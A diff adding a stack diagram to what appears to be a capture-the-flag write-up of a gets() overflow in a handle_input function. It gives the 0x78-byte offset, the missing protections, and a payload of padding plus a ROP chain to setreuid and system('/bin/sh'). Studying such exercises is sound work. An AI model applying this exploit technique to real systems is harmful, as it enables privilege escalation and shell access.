@@ -37,6 +37,22 @@ return;                          // (2) branch via the overwritten return addres
 ```
 
 Return address = `rbp+0x8` → **0x78 = 120 bytes** from the buffer. No canary, so overwrite it directly.
+
+### Stack diagram — frame of `handle_input` at `gets()` (no canary)
+
+```
+ high addr ┌────────────────────────┐
+ off 0x78  │ ROP chain               │ ◄── setreuid(1031,1031); system("/bin/sh")
+           ├────────────────────────┤ ◄── return address
+           │ saved RBP + slack  (8)   │ ◄──┐ b"A"*0x78
+ rbp-0x70  │ buf           (112)      │ ◄──┘ gets() ▲   (first 4B ≠ "GET"/"SET"
+ low addr  └────────────────────────┘        → "unknown command" → normal return → ROP)
+
+payload = b"A"*0x78 + rop
+```
+
+No canary + No PIE + No RELRO: the overwritten return address jumps straight into
+the libc chain. The elaborate djb2 hash table is a decoy — this `gets` is the bug.
 Make the first 4 bytes differ from the commands (`"AAAA"`) → `unknown command` → **normal return** → ROP.
 
 ---
